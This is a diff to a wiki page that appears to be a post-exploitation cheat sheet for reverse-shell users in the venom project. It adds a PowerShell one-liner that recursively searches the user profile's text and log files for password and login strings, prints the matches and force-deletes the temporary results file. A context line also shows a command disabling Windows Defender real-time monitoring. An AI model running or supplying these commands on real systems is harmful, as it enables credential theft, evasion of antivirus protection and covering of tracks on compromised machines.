@@ -252,6 +252,10 @@
 
     Set-MpPreference -DisableRealtimeMonitoring $True
 
+⭕ Search for paswords inside text (txt) or log (log) files recursive 🔑 **Privileges:** UserLand
+
+    cd $Env:USERPROFILE|findstr /s /I /C:"passw" *.txt *.log >> $Env:TMP\passwd.txt;cd $Env:USERPROFILE|findstr /s /I /C:"login" *.txt *.log >> $Env:TMP\passwd.txt;Get-Content $Env:TMP\passwd.txt;Remove-Item $Env:TMP\passwd.txt -Force
+
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
